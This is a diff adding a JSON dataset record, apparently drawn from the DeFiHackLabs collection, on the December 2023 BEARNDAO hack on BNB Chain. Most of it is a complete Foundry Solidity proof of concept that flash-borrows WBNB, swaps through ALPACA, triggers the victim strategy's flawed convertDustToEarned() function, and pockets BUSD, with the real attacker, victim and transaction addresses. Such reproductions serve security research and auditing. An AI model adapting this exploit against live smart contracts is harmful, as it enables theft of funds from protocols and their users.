@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20231205_bearndao",
+  "slug": "bearndao_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "BEARNDAO",
+  "attack_date": "2023-12-05",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BEARNDAO - Business Logic Flaw - Lost: ~$769k - Lost: ~$769k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$769K\n// Attacker : https://bscscan.com/address/0xce27b195fa6de27081a86b98b64f77f5fb328dd5\n// Attack Contract : https://bscscan.com/address/0xe1997bc971d5986aa57ee8ffb57eb1deba4fdaaa\n// Victim Contract : https://bscscan.com/address/0x21125d94cfe886e7179c8d2fe8c1ea8d57c73e0e\n// Attack Tx : https://explorer.phalcon.xyz/tx/bsc/0x51913be3f31d5ddbfc77da789e5f9653ed6b219a52772309802226445a1edd5f\n\n// @Analysis\n// https://twitter.com/AnciliaInc/status/1732159377749180646\n\ninterface IBvaultsStrategy {\n    function convertDustToEarned() external;\n}\n\ncontract ContractTest is Test {\n    IERC20 private constant WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IERC20 private constant ALPACA = IERC20(0x8F0528cE5eF7B51152A59745bEfDD91D97091d2F);\n    IERC20 private constant BUSD = IERC20(0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56);\n    Uni_Pair_V2 private constant CAKE_WBNB = Uni_Pair_V2(0x0eD7e52944161450477ee417DE9Cd3a859b14fD0);\n    Uni_Router_V2 private constant Router = Uni_Router_V2(0x05fF2B0DB69458A0750badebc4f9e13aDd608C7F);\n    IBvaultsStrategy private constant BvaultsStrategy = IBvaultsStrategy(0x21125d94Cfe886e7179c8D2fE8c1EA8D57C73E0e);\n    address private constant exploitContractAddr = 0xe1997bC971D5986AA57Ee8ffB57eb1DeBa4fDAaa;\n    address private constant helperExpContractAddr = 0x1ccC8eE8Ad0f70E0Bb362d56035fF241755192b1;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 34_099_688);\n        vm.label(address(WBNB), \"WBNB\");\n        vm.label(address(ALPACA), \"ALPACA\");\n        vm.label(address(BUSD), \"BUSD\");\n        vm.label(address(CAKE_WBNB), \"CAKE_WBNB\");\n        vm.label(address(Router), \"Router\");\n        vm.label(address(BvaultsStrategy), \"BvaultsStrategy\");\n    }\n\n    function testExploit() public {\n        deal(address(WBNB), address(this), 0);\n        deal(address(BUSD), address(this), 0);\n        emit log_named_decimal_uint(\n            \"Exploiter amount of BUSD before attack\", BUSD.balanceOf(address(this)), BUSD.decimals()\n        );\n\n        CAKE_WBNB.swap(0, 10_000 * 1e18, address(this), abi.encode(0));\n\n        emit log_named_decimal_uint(\n            \"Exploiter amount of BUSD after attack\", BUSD.balanceOf(address(this)), BUSD.decimals()\n        );\n    }\n\n    function pancakeCall(address _sender, uint256 _amount0, uint256 _amount1, bytes calldata _data) external {\n        WBNB.approve(address(Router), type(uint256).max);\n        ALPACA.approve(address(Router), type(uint256).max);\n        WBNB_ALPACA();\n        // Flawed function\n        BvaultsStrategy.convertDustToEarned();\n        ALPACA_WBNB();\n        WBNB_BUSD();\n        // Here there was a transfer of WBNB amount (for repaying flashloan) from second exploit contract (selfdestructed) to this contract\n        deal(address(WBNB), address(this), WBNB.balanceOf(address(this)) + 10e17);\n\n        // Flashloan repay\n        uint256 transferAmount = getAmount();\n        WBNB.transfer(address(CAKE_WBNB), transferAmount);\n    }\n\n    function WBNB_ALPACA() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(ALPACA);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WBNB.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    function ALPACA_WBNB() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(ALPACA);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            ALPACA.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    function WBNB_BUSD() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(BUSD);\n        uint256 amountIn = WBNB.balanceOf(address(this)) - getAmount() + 10e17;\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(amountIn, 0, path, address(this), block.timestamp);\n    }\n\n    function getAmount() internal returns (uint256) {\n        // Value taken from original, selfdestructed contract. Used in amount calculation\n        uint256 amount = uint256(vm.load(exploitContractAddr, bytes32(uint256(6))));\n        return ((amount / 9975) * 10_000) + 10_000;\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-12/BEARNDAO_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$769k"
+  }
+}
